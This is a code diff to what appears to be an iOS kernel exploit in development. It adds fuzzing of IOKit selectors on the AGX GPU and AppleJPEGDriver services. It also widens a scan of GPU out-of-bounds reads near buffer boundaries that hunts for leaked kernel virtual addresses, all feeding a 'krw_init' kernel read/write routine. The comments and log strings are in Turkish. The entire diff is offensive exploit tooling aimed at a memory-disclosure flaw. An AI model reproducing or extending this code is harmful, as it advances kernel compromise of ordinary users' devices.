@@ -18,6 +18,11 @@
 #define OBSERVER_SURFACE_MATRIX_ENABLED 1
 #endif
 
+/* AGX type=1 secici/komut ve JPEG registry/yapi genisletilmis tarama (0 = kapali, 1 = acik) */
+#ifndef OBSERVER_DEEP_PROBE_ENABLED
+#define OBSERVER_DEEP_PROBE_ENABLED 1
+#endif
+
 extern mach_port_t bootstrap_port;
 extern kern_return_t bootstrap_look_up(mach_port_t bp, const char *service_name, mach_port_t *sp);
 
@@ -149,6 +154,14 @@ static uint64_t extract_kva_candidate(uint64_t val) {
     return 0;
 }
 
+static const char *classify_non_kva_word(uint64_t val) {
+    if (val == 0) return "zero";
+    if (val >= 0x100000000ULL && val < 0x2000000000ULL) return "u32_or_gpu_va";
+    if (val >= 0x100000000ULL && val < 0x10000000000ULL) return "user_ptr_like";
+    if (val <= 0x10000000ULL) return "size_or_flags";
+    return "other_64bit";
+}
+
 static NSString *normal_xml(void) {
     return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -262,6 +275,14 @@ static io_service_t find_agx_service(const char **out_name) {
     return 0;
 }
 
+static void log_agx_word_details(uint32_t sid, const uint64_t words[6]) {
+    observer_log(@"[AGXWords:sid=%u] w2=0x%llx(%s) w4=0x%llx(%s) w5_span=0x%llx",
+                 sid,
+                 (unsigned long long)words[2], classify_non_kva_word(words[2]),
+                 (unsigned long long)words[4], classify_non_kva_word(words[4]),
+                 (unsigned long long)words[5]);
+}
+
 static uint64_t agx_map_sid(uint32_t sid,
                             io_connect_t *out_ac,
                             uint64_t *out_span,
@@ -308,6 +329,7 @@ static uint64_t agx_map_sid(uint32_t sid,
     };
     observer_log(@"[AGXMap:sid=%u] kr=0x%x osz=0x%zx w=[0x%llx,0x%llx,0x%llx,0x%llx,0x%llx,0x%llx]",
                  sid, kr, osz, words[0], words[1], words[2], words[3], words[4], words[5]);
+    log_agx_word_details(sid, words);
 
     for (size_t i = 0; i < 6; i++) {
         uint64_t c = extract_kva_candidate(words[i]);
@@ -334,6 +356,128 @@ static uint64_t agx_map_sid(uint32_t sid,
     return ga;
 }
 
+#if OBSERVER_DEEP_PROBE_ENABLED
+static void probe_agx_type1_selectors_and_cmds(uint32_t sampleSid) {
+    const char *svcName = "none";
+    io_service_t agx = find_agx_service(&svcName);
+    if (!agx) {
+        observer_log(@"[AGXProbe] AGX servisi bulunamadı.");
+        return;
+    }
+
+    io_connect_t ac = 0;
+    kern_return_t okr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
+    IOObjectRelease(agx);
+    if (okr != KERN_SUCCESS || !ac) {
+        observer_log(@"[AGXProbe:%s] type=1 IOServiceOpen kr=0x%x", svcName, okr);
+        return;
+    }
+
+    uint32_t cmdCodes[] = { 0x82U, 0x00U, 0x01U, 0x02U, 0x80U, 0x81U, 0x83U, 0x84U };
+    uint32_t notableCount = 0;
+
+    for (uint32_t sel = 0; sel <= 32; sel++) {
+        for (size_t ci = 0; ci < sizeof(cmdCodes) / sizeof(cmdCodes[0]); ci++) {
+            uint8_t in[0x100] = {0};
+            uint8_t outBuf[0x200] = {0};
+            size_t osz = sizeof(outBuf);
+
+            *(uint32_t *)(in + 0x00) = cmdCodes[ci];
+            *(uint32_t *)(in + 0x38) = sampleSid;
+
+            kern_return_t kr = IOConnectCallMethod(ac, sel, NULL, 0, in, sizeof(in),
+                                                   NULL, NULL, outBuf, &osz);
+            uint64_t o0 = 0, o1 = 0, o2 = 0, o3 = 0;
+            memcpy(&o0, outBuf + 0x00, sizeof(o0));
+            memcpy(&o1, outBuf + 0x08, sizeof(o1));
+            memcpy(&o2, outBuf + 0x10, sizeof(o2));
+            memcpy(&o3, outBuf + 0x18, sizeof(o3));
+
+            bool nonZeroOut = (o0 != 0 || o1 != 0 || o2 != 0 || o3 != 0);
+            bool unusualKr = (kr != (kern_return_t)0xe00002c2 &&
+                              kr != (kern_return_t)0xe00002bc &&
+                              kr != (kern_return_t)0xe00002c7);
+
+            if (unusualKr || nonZeroOut) {
+                notableCount++;
+                if (notableCount <= 24) {
+                    observer_log(@"[AGXProbe:%s:sel=%u:cmd=0x%x] kr=0x%x osz=0x%zx o=[0x%llx,0x%llx,0x%llx,0x%llx]",
+                                 svcName, sel, cmdCodes[ci], kr, osz, o0, o1, o2, o3);
+                }
+            }
+        }
+    }
+
+    observer_log(@"[AGXProbe:%s] type=1 tarama bitti (notable=%u).", svcName, notableCount);
+    IOServiceClose(ac);
+}
+
+static void probe_jpeg_registry_and_extra_structs(void) {
+    io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching("AppleJPEGDriver"));
+    if (!s) {
+        observer_log(@"[JPEGDeep] AppleJPEGDriver servisi bulunamadı.");
+        return;
+    }
+
+    CFMutableDictionaryRef props = NULL;
+    kern_return_t pkr = IORegistryEntryCreateCFProperties(s, &props, kCFAllocatorDefault, 0);
+    if (pkr == KERN_SUCCESS && props) {
+        CFIndex keyCount = CFDictionaryGetCount(props);
+        observer_log(@"[JPEGDeep:Reg] CreateCFProperties kr=0x%x keys=%ld", pkr, (long)keyCount);
+        CFRelease(props);
+    } else {
+        observer_log(@"[JPEGDeep:Reg] CreateCFProperties kr=0x%x", pkr);
+    }
+
+    io_connect_t conn = 0;
+    kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &conn);
+    IOObjectRelease(s);
+    if (okr != KERN_SUCCESS || !conn) {
+        observer_log(@"[JPEGDeep:Reg] IOServiceOpen kr=0x%x", okr);
+        return;
+    }
+
+    size_t extraSizes[] = { 16, 32, 128, 512 };
+    uint32_t targetSels[] = { 0, 1, 2, 3, 4, 8, 16 };
+
+    for (size_t si = 0; si < sizeof(targetSels) / sizeof(targetSels[0]); si++) {
+        uint32_t sel = targetSels[si];
+        for (size_t zi = 0; zi < sizeof(extraSizes) / sizeof(extraSizes[0]); zi++) {
+            size_t inSz = extraSizes[zi];
+            uint8_t *stIn = calloc(1, inSz);
+            if (!stIn) continue;
+
+            *(uint32_t *)(stIn + 0) = (uint32_t)inSz;
+            if (inSz >= 16) {
+                *(uint32_t *)(stIn + 4) = 64;
+                *(uint32_t *)(stIn + 8) = 64;
+                *(uint32_t *)(stIn + 12) = 1111970369;
+            }
+
+            uint64_t scOut[4] = {0};
+            uint32_t scCnt = 4;
+            uint8_t stOut[256] = {0};
+            size_t stSz = sizeof(stOut);
+
+            kern_return_t kr = IOConnectCallMethod(conn, sel, NULL, 0, stIn, inSz,
+                                                   scOut, &scCnt, stOut, &stSz);
+            uint64_t w0 = 0, w1 = 0;
+            memcpy(&w0, stOut + 0, sizeof(w0));
+            memcpy(&w1, stOut + 8, sizeof(w1));
+
+            if (kr != (kern_return_t)0xe00002c2 || scOut[0] != 0 || scOut[1] != 0 || w0 != 0 || w1 != 0) {
+                observer_log(@"[JPEGDeep:Extra:sel=%u:in=%zu] kr=0x%x sc=[0x%llx,0x%llx] w=[0x%llx,0x%llx] sz=0x%zx",
+                             sel, inSz, kr, scOut[0], scOut[1], w0, w1, stSz);
+            }
+
+            free(stIn);
+        }
+    }
+
+    IOServiceClose(conn);
+}
+#endif
+
 static kern_return_t query_connect_attr_stub(io_connect_t connect, const char *attr, uint64_t *val) {
     (void)connect;
     (void)attr;
@@ -341,6 +485,7 @@ static kern_return_t query_connect_attr_stub(io_connect_t connect, const char *a
     return KERN_NOT_SUPPORTED;
 }
 
+#if OBSERVER_SURFACE_MATRIX_ENABLED
 static void probe_iokit_interface_matrix(io_connect_t surfConn) {
     const char *services[] = {
         "IOMobileFramebuffer",
@@ -412,6 +557,7 @@ static void probe_iokit_interface_matrix(io_connect_t surfConn) {
                      (unsigned long long)bprVal, (unsigned long long)pfVal);
     }
 }
+#endif
 
 static void probe_alt_service_queries(void) {
     const char *svcNames[] = { "IOMobileFramebuffer", "AppleJPEGDriver" };
@@ -445,6 +591,10 @@ static void probe_alt_service_queries(void) {
         }
         IOObjectRelease(s);
     }
+
+#if OBSERVER_DEEP_PROBE_ENABLED
+    probe_jpeg_registry_and_extra_structs();
+#endif
 }
 
 static bool create_read_pipeline(void) {
@@ -509,37 +659,51 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     }
 }
 
-static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
+static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize, uint64_t span) {
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
 
-    int64_t windowDeltas[] = {
-        0x0LL,
-        0x8LL,
-        0x10LL,
-        0x40LL,
-        0x100LL,
-        0x1000LL,
-        0x4000LL,
-        0x3fff8LL,
-        0x40000LL,
-        0x40008LL,
-        0x40040LL,
-        0x40100LL,
-        0x41000LL,
-        0x50000LL,
-        0x80000LL,
-        0x100000LL,
-        0x180000LL,
-        0x200000LL,
-        0x300000LL,
+    int64_t baseDeltas[] = {
+        0x0LL, 0x8LL, 0x10LL, 0x40LL, 0x100LL, 0x1000LL, 0x4000LL, 0x10000LL,
+        0x3fff8LL, 0x40000LL, 0x40008LL, 0x40040LL, 0x40100LL, 0x41000LL,
+        0x50000LL, 0x80000LL, 0x100000LL, 0x180000LL, 0x200000LL, 0x300000LL,
         0x3ffff8LL
     };
+
+    int64_t boundaryOffsets[] = {
+        -0x10LL, -0x8LL, 0x0LL, 0x8LL, 0x10LL, 0x40LL, 0x100LL, 0x1000LL, 0x4000LL, 0x10000LL
+    };
+
+    int64_t combined[64] = {0};
+    size_t totalCnt = 0;
+
+    for (size_t i = 0; i < sizeof(baseDeltas) / sizeof(baseDeltas[0]); i++) {
+        int64_t cand = baseDeltas[i];
+        bool dup = false;
+        for (size_t k = 0; k < totalCnt; k++) {
+            if (combined[k] == cand) { dup = true; break; }
+        }
+        if (!dup && totalCnt < 64) combined[totalCnt++] = cand;
+    }
+
+    int64_t anchors[2] = { (int64_t)allocSize, (int64_t)span };
+    for (size_t a = 0; a < 2; a++) {
+        if (anchors[a] <= 0) continue;
+        for (size_t b = 0; b < sizeof(boundaryOffsets) / sizeof(boundaryOffsets[0]); b++) {
+            int64_t cand = anchors[a] + boundaryOffsets[b];
+            if (cand < 0 || !pp_validate_gpu_offset(cand)) continue;
+            bool dup = false;
+            for (size_t k = 0; k < totalCnt; k++) {
+                if (combined[k] == cand) { dup = true; break; }
+            }
+            if (!dup && totalCnt < 64) combined[totalCnt++] = cand;
+        }
+    }
 
     uint64_t leakedKva = 0;
     uint64_t nonZeroCount = 0;
 
-    for (size_t i = 0; i < sizeof(windowDeltas) / sizeof(windowDeltas[0]); i++) {
-        int64_t d = windowDeltas[i];
+    for (size_t i = 0; i < totalCnt; i++) {
+        int64_t d = combined[i];
         bool ok = false;
         uint64_t gpuVal = raw_gpu_read64_on_buf(buf, d, &ok);
         bool inCpuBounds = (cpuBase != NULL && d >= 0 && (size_t)d + sizeof(uint64_t) <= allocSize);
@@ -559,8 +723,8 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
                      (long long)d, inCpuBounds ? 1 : 0, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
     }
 
-    observer_log(@"[DeltaScanSummary] nonZeroCount=%llu leakedKva=0x%llx",
-                 (unsigned long long)nonZeroCount, (unsigned long long)leakedKva);
+    observer_log(@"[DeltaScanSummary] count=%zu nonZeroCount=%llu leakedKva=0x%llx",
+                 totalCnt, (unsigned long long)nonZeroCount, (unsigned long long)leakedKva);
     return leakedKva;
 }
 
@@ -626,6 +790,10 @@ int krw_init(void) {
     if (!gCtrlSid) {
         return KRW_ERR_SURFACE_CREATE;
     }
+
+#if OBSERVER_DEEP_PROBE_ENABLED
+    probe_agx_type1_selectors_and_cmds(gCtrlSid);
+#endif
 
     gDev = MTLCreateSystemDefaultDevice();
     gQueue = [gDev newCommandQueue];
@@ -710,7 +878,7 @@ int krw_init(void) {
             observer_log(@"[F1OOB:sid=%u] rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
                          sid, rdOk ? 1 : 0, gpuVal0, cpuVal0);
 
-            uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc);
+            uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc, span);
             if (foundKva == 0 && scannedKva != 0) {
                 foundKva = scannedKva;
             }
